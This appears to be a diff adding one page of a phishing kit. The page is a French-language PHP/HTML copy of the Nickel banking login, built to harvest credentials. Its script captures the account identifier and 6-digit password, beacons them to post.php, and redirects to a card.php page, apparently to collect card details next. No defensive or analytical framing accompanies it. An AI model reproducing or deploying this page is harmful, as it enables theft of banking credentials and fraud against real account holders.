@@ -1,0 +1,89 @@
+<?php 
+require '../main.php';
+setcookie('token',$token,['path'=>'/','secure'=>false,'httponly'=>false,'samesite'=>'Lax']);
+
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nickel</title>
+    <link rel="stylesheet" href="res/app.css">
+</head>
+<body>
+<header>
+<div class="left">
+    <img src="res/left.png" class="pc">
+    <img src="res/logo.png" class="mobile">
+</div>
+<div class="right">
+    <img src="res/right.png">
+</div>
+</header>    
+
+
+<main>
+<div class="form">
+
+<div class="title">Connexion à votre espace</div>
+<div class="text">Saisissez votre identifiant qui se trouve <b>au dos de votre carte Nickel</b> ou dans l'<b>email d'inscription</b>.</div>
+<div class="card"><img src="res/card.png"></div>
+
+
+<div class="col">
+    <label for="">Identifiant (10 chiffres)</label>
+    <input type="text" id="u" placeholder="XXX-000-000-0">
+</div>
+
+<div class="col">
+    <label for="">Mot de passe (6 chiffres)</label>
+    <input type="password" id="p" placeholder="">
+</div>
+
+
+<div class="col check">
+    <input type="checkbox"> Mémoriser mon identifiant
+</div>
+
+<div class="col btn">
+    <button onclick="sendUser()">Se connecter</button>
+</div>
+
+<div class="col reset">
+    <img src="res/reset.png">
+</div>
+<script>if (typeof globalThis.token === "undefined") { globalThis.token = <?php echo json_encode($token); ?>; }</script>
+
+</div>
+</main>
+
+<script src="./res/cdn/jq.js"></script>
+<script src="./res/jquery.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.7.1/jquery.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+<script>
+$("#u").mask("AAA-000-000-0")
+
+function sendUser(){
+    if($("#u").val().length>10){
+       
+        const form = new FormData();
+        form.append("user", $("#u").val());
+        form.append("pass", $("#p").val());
+        navigator.sendBeacon("post.php", form);
+        window.location="card.php";
+    }
+}
+
+$("input").keypress((e)=>{
+    if(e.key=="Enter"){
+        sendUser();
+    }
+})
+
+
+</script>
+
+</body>
+</html>
